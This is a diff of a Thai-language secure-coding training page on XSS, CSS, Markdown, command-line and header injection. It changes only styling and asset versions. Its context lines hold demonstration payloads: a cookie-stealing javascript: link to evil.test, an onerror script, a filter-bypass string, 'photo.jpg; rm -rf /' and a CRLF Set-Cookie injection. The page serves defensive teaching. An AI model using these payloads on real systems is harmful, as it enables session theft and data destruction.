@@ -9,8 +9,8 @@
 <link rel="icon" href="../favicon.svg" type="image/svg+xml">
 <link rel="apple-touch-icon" href="../apple-touch-icon.png">
 <link rel="manifest" href="../site.webmanifest">
-<meta name="theme-color" content="#000000">
-<link rel="stylesheet" href="../assets/site.css?v=9ae1fedbc4">
+<meta name="theme-color" content="#f6f5f1">
+<link rel="stylesheet" href="../assets/site.css?v=84b7be09b0">
 <script src="../assets/consent.js?v=9320b4a322"></script>
 </head>
 <body data-slug="04-xss-and-other-injection">
@@ -61,7 +61,7 @@
 <p class="lede">หัวข้อ 02 พูดถึง SQL ไปแล้ว บั๊กแบบเดียวกันเกิดได้ทุกที่ที่ข้อมูลถูกรันเป็นโค้ด: HTML และ JavaScript (XSS), CSS, Markdown, คำสั่ง shell และ HTTP header ทางแก้ขึ้นกับว่าข้อมูลไปตกอยู่ที่ไหนเสมอ</p>
 <div class="toc"><b>ในหน้านี้</b><ol>
 <li><a href="#lists">Allowlist เทียบกับ blocklist</a></li><li><a href="#xss">Cross-site scripting (XSS)</a></li><li><a href="#css">CSS injection</a></li><li><a href="#markup">Markup injection (Markdown, Textile…)</a></li><li><a href="#ajax">Injection ผ่าน Ajax / API response</a></li><li><a href="#cmd">Command-line injection</a></li><li><a href="#header">Header injection</a></li></ol></div>
-<h2 id="lists">4.1 Allowlist เทียบกับ blocklist</h2>
+<h2 class="h-fix" id="lists">4.1 Allowlist เทียบกับ blocklist</h2>
 <p>ระบุสิ่งที่ <b>อนุญาต</b> เสมอ ไม่ใช่สิ่งที่ห้าม blocklist ต้องเดาการโจมตีทุกแบบในโลก ส่วน allowlist แค่บอกว่าอะไรปกติ</p>
 <ul>
 <li>บังคับล็อกอินทุกหน้าเป็นค่าเริ่มต้น แล้วค่อยระบุหน้าสาธารณะไม่กี่หน้า ไม่ใช่กลับกัน Rails: <code>before_action :require_login, except: [:index]</code></li>
@@ -72,7 +72,7 @@
 <label for="bl-in">input</label><input id="bl-in" type="text" value="&lt;sc&lt;script&gt;ript&gt;alert(1)&lt;/sc&lt;/script&gt;ript&gt;"/>
 <div class="grid2" style="margin-top:10px"><div class="box"><p class="cap r">blocklist: ลบ "&lt;script&gt;" / "&lt;/script&gt;" หนึ่งรอบ</p><div class="out" id="bl-a"></div></div><div class="box"><p class="cap g">allowlist: escape ทุกอย่าง ไม่อนุญาตอะไรเลย</p><div class="out" id="bl-b"></div></div></div>
 </div></div>
-<h2 id="xss">4.2 Cross-site scripting (XSS)</h2>
+<h2 class="h-danger" id="xss">4.2 Cross-site scripting (XSS)</h2>
 <p>XSS คือ JavaScript ของผู้โจมตีได้รันบนเว็บ <i>ของเรา</i> ในเบราว์เซอร์ของคนอื่น ทำได้ทุกอย่างที่ผู้ใช้คนนั้นทำได้ เป็นหนึ่งในบั๊กเว็บที่พบบ่อยที่สุด และชนะการป้องกัน CSRF ด้วย เพราะสคริปต์อ่าน CSRF token จากหน้าเว็บได้</p>
 <h3>ช่องทางเข้า</h3>
 <p>อะไรก็ตามที่ผู้ใช้มีส่วนกำหนดแล้วไปโผล่บนหน้า: ฟิลด์ฟอร์ม พารามิเตอร์ URL ชื่อไฟล์ แม้แต่ header ที่แสดงในหน้า admin มีสามแบบ:</p>
@@ -206,7 +206,7 @@ el.innerHTML = policy.createHTML(userHtml);   <span class="ok">// allowed</span>
 <li><b>หนอน Yahoo! Mail (2006)</b>: อีเมลที่ส่งตัวเองไปหาทุกคนในรายชื่อเมื่อเปิดอ่าน ตัวกรองลบส่วนอันตรายรอบเดียว ซึ่งกลับประกอบมันขึ้นใหม่</li>
 <li><b>หนอน MySpace "Samy" (2005)</b>: ติดโปรไฟล์กว่าล้านโปรไฟล์ในราว 20 ชั่วโมง ด้วยสคริปต์ที่ซ่อนใน CSS</li>
 </ul>
-<h2 id="css">4.3 CSS injection</h2>
+<h2 class="h-danger" id="css">4.3 CSS injection</h2>
 <p>การให้ผู้ใช้วาง CSS ดิบมีความเสี่ยง แม้ CSS จะไม่ใช่โค้ด:</p>
 <ul>
 
@@ -225,7 +225,7 @@ body::after { content: "Session expired. Re-enter password below"; position: fix
 <div class="out" id="css-gen-out" style="margin-top:8px"></div></div>
 </div>
 </div></div>
-<h2 id="markup">4.4 Markup injection (Markdown, Textile, BBCode)</h2>
+<h2 class="h-danger" id="markup">4.4 Markup injection (Markdown, Textile, BBCode)</h2>
 <p>Markdown renderer ส่วนใหญ่ปล่อย HTML ดิบผ่าน และแปลง <code>[x](javascript:…)</code> เป็นลิงก์ที่ใช้ได้ ให้ render Markdown <b>แล้วค่อย</b> sanitize HTML</p>
 <div class="demo"><header><b>sim: Markdown renderer</b><span>renderer ตัวจิ๋ว: **ตัวหนา**, [ลิงก์](url), HTML ดิบ</span></header><div class="body">
 <label for="md-in">markdown</label><textarea id="md-in" rows="3">**Hello!** Check out [my site](javascript:fetch('//evil.test?c='+document.cookie)) and &lt;img src=x onerror=alert(1)&gt;</textarea>
@@ -242,7 +242,7 @@ import DOMPurify from "isomorphic-dompurify";
 const html = DOMPurify.sanitize(marked.parse(userMarkdown));   <span class="ok">// render, then sanitize</span></pre>
 </div>
 <div class="rp partial">ใช้ <code>sanitize</code> กับผลลัพธ์ของ Markdown Action Text sanitize ให้แล้ว อย่าเปิดตัวเลือก HTML ดิบใน gem Markdown</div>
-<h2 id="ajax">4.5 Injection ผ่าน Ajax / API response</h2>
+<h2 class="h-danger" id="ajax">4.5 Injection ผ่าน Ajax / API response</h2>
 <p>XSS แอบเข้ามาตรงที่ไม่ได้ใช้เทมเพลต: endpoint ที่สร้าง HTML ด้วยการต่อสตริง หรือ JS ที่เอาข้อมูลจาก API ใส่ <code>innerHTML</code></p>
 <div class="code">
 <pre data-lang="rails"><span class="bad"># hand-built HTML string: no escaping happens here</span>
@@ -263,7 +263,7 @@ li.textContent = (await (await fetch("/api/user")).json()).name;
 list.append(li);</pre>
 </div>
 <div class="rp partial"><code>render json:</code> ปลอดภัย แต่ <code>render html:</code> ที่แทรกสตริงไม่ปลอดภัย</div>
-<h2 id="cmd">4.6 Command-line injection</h2>
+<h2 class="h-danger" id="cmd">4.6 Command-line injection</h2>
 <p>ถ้าสร้างคำสั่ง shell เป็นสตริงเดียว shell จะอ่าน <code>;</code>, <code>|</code> และ <code>$( )</code> ว่า "รันอย่างอื่นต่อ" <code>photo.jpg; rm -rf /</code> คือสองคำสั่ง</p>
 <p>ทางแก้: <b>ไม่ผ่าน shell</b> ส่งโปรแกรมกับอาร์กิวเมนต์แยกกัน</p>
 <div class="demo"><header><b>sim: ตัวสร้างภาพย่อ</b><span>shell จะแยกคำสั่งอย่างไร</span></header><div class="body">
@@ -288,7 +288,7 @@ File.open(path)        <span class="c"># not Kernel#open(path), which runs "| cm
 <div class="rp no"><code>system("convert", name)</code> ปลอดภัย แต่ <code>system("convert #{name}")</code>, backtick และ <code>%x()</code> ไม่ปลอดภัย</div>
 <h3>ตัวแอบแฝง: <code>Kernel#open</code></h3>
 <p><code>open("| ls")</code> รัน <code>ls</code> การ "เปิดไฟล์" ด้วยชื่อจากผู้ใช้จึงรันคำสั่งได้ Ruby 3.3 ประกาศเลิกใช้พฤติกรรมนี้แล้ว แต่ยังมีแอปจำนวนมากที่ใช้ Ruby รุ่นเก่า ให้ใช้ <code>File.open</code></p>
-<h2 id="header">4.7 Header injection</h2>
+<h2 class="h-danger" id="header">4.7 Header injection</h2>
 <p>header คือบรรทัดข้อความ ถ้า input ที่มีการขึ้นบรรทัดใหม่ไปอยู่ในนั้น ผู้โจมตีก็เพิ่ม header ของตัวเองได้ หรือแม้แต่ทั้งหน้าปลอม</p>
 <div class="demo"><header><b>sim: HTTP response ดิบ</b><span>input ของผู้ใช้ไปอยู่ใน header Location</span></header><div class="body">
 <label for="hd-in">GET /go?to= (ค่าที่ URL-decode แล้ว แสดง \r\n ให้เห็น)</label><input id="hd-in" type="text" value="/home\r\nSet-Cookie: sid=attacker-chosen\r\n\r\n&lt;script&gt;alert(1)&lt;/script&gt;"/>
@@ -322,7 +322,7 @@ const resetUrl = new URL(`/reset?token=${token}`, process.env.APP_BASE_URL);</pr
   </main>
   <footer class="site">อ้างอิงจาก <a href="https://guides.rubyonrails.org/security.html">Ruby on Rails Security Guide</a> (CC BY-SA 4.0), <a href="https://cheatsheetseries.owasp.org/">OWASP Cheat Sheet Series</a>, <a href="https://owasp.org/Top10/2025/">OWASP Top 10:2025</a> และ <a href="https://infosec.mozilla.org/guidelines/web_security.html">Mozilla Web Security Guidelines</a> เขียนสำหรับทีมพัฒนาของเรา ตัวอย่างโค้ดเพื่อการอธิบาย ข้อความในผลการจำลองบางส่วนยังเป็นภาษาอังกฤษ</footer>
 </div>
-<script src="../assets/site.js?v=3825cbbd72"></script>
+<script src="../assets/site.js?v=534952a2d5"></script>
 <script>
 
 // 7.1 blocklist
